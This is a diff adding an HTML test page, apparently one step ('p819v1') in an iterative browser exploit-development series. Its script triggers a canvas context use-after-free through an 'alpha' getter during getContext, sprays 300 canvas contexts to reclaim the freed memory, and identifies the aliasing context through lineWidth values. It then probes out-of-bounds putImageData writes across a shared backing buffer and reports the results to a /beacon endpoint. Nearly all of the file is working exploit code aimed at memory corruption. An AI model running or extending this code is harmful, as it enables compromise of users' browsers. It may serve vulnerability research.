@@ -1,0 +1,137 @@
+<!--
+  p819v1 — cross-forward OOB: write OOB on ONE side, read on the OTHER
+  (the p817 cross law says the backing is shared — maybe the OOB write's
+  bytes DID land somewhere and the readback failed only because the row1
+  readback was clamped by the source canvas's OWN dims).
+
+  p818's failure shape: staleCtx had putImageData(OOB) — and stale's
+  getImageData(h=2) returned zeros in row1. But the OTHER canvas (alias)
+  has its OWN dims 48x1 as well. If the shared backing is addressed via
+  the (canvas, x, y) triple, the OOB bytes from stale might be readable
+  from the alias if its dims differ — so:
+    S1: make ALIAS canvas TALLER (48x4) — its row1 is declared memory
+    S2: stale writes OOB (48x1) at y=1 — hopefully into alias's row1
+    S3: alias reads its own row1: if bytes == stale's OOB inject, the
+        OOB write crossed the SHARED backing by row offset = the pitch
+        channel, and the readback dims were the blocker in p818.
+
+  Also S4: wider canvas on stale side (48x4) + OOB write at row index
+  (x=48, y=0) = the FURTHEST pixel right past the end — read from the
+  alias's taller canvas. This separates "write landed in the bytes
+  after buffer" (visible from DIFFERENT canvas SAME buffer if the
+  buffer itself is shared) from "write discarded by source dim clamp".
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p819v1 - cross-forward OOB read/write</title></head>
+<body><pre id="out">p819v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P819-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p819v1 start');
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  /* NOTE: trigger canvas at 48x1 — this is the stale side. */
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  /* paths: spray 300 ctxs on 48x1 canvases (same as p812/p817) */
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  var aliasCanvas=sprayCtxs[aliasIdx].canvas;
+  bk('S1-OK','aliasIdx='+aliasIdx+'(48x1 default)');
+
+  /* S2: the alias canvas is NOT resizable via ctx — width change
+     resets the backing. Test the only path we have: DELETE the alias
+     canvas's backing by setting width, then re-write. Width set
+     invalidates the buffer on the other ctx? — this tests if the
+     backing pointer is per-canvas-lifetime (reset on width) or
+     per-ctx (reset on ctx). */
+  try{
+    aliasCanvas.width = 48;    // same width, no change
+    aliasCanvas.height = 4;    // height resize: alias's row1..3 now declared
+    bk('S2','alias resized to 48x4; backing state unknown');
+  }catch(e){bk('S2-ERR', e.message);}
+
+  /* S3: draw a UNIQUE pattern via the STALE side (48x1) into row 0,
+     and one into row1 via an OOB putImageData(x=0,y=1) (we know the
+     call survives from p818), then read rows 0 and 1 from the ALIAS
+     (now 48x4). */
+  var c2=document.createElement('canvas'); c2.width=4; c2.height=1;
+  var c2x=c2.getContext('2d');
+  try{
+    // stamp A: draw on the STALE (its own row0)
+    staleCtx.fillStyle='#1A1B1C';
+    staleCtx.fillRect(0,0,48,1);
+    // read back on the ALIAS: stale row0 bytes should show up in alias row0
+    var id0 = alias.getImageData(0,0,48,1);
+    var row0='';
+    for (var j=0;j<8;j++) row0 += ('0'+id0.data[j].toString(16)).slice(-2);
+    bk('S3','alias-row0 (stale-painted)='+row0);
+  }catch(e){bk('S3-ERR', e.message);}
+
+  /* S4: OOB write via the stale at y=1, read via the ALIAS row1. */
+  try{
+    c2x.fillStyle='#3E5F70'; c2x.fillRect(0,0,4,1);
+    var idOob = c2x.getImageData(0,0,4,1);
+    try{
+      staleCtx.putImageData(idOob, 0, 1);   // y=1 OOB for stale (48x1 canvas)
+      bk('S4','OOB putImageData(y=1) on stale survived');
+    }catch(e){bk('S4-ERR','OOB threw: '+e.message);}
+    // read row1 from the ALIAS (48x4 — declared row1)
+    try{
+      var idr = alias.getImageData(0,1,4,1);
+      var row1='';
+      for (var k=0;k<8;k++) row1 += ('0'+idr.data[k].toString(16)).slice(-2);
+      bk('S4','alias-row1 (stale-OOB-painted)='+row1+
+         ' (3e5f70ff-pattern => OOB write CROSSED to shared backing by row)');
+    }catch(e){bk('S4-ERR','alias row1 read: '+e.message);}
+  }catch(e){bk('S4-ERR', 'c2-stage: '+e.message);}
+
+  /* S5: cross-direction sanity: the other side draws row0, read on stale */
+  try{
+    alias.fillStyle='#77AABB';
+    alias.fillRect(0,0,48,1);
+    var s1 = staleCtx.getImageData(0,0,4,1);
+    var rowS='';
+    for (var k2=0;k2<8;k2++) rowS += ('0'+s1.data[k2].toString(16)).slice(-2);
+    bk('S5','stale-row0 (alias-painted)='+rowS+' (77aabbff => cross-ok)');
+  }catch(e){bk('S5-ERR', e.message);}
+
+  bk('DONE','p819 v1 complete');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
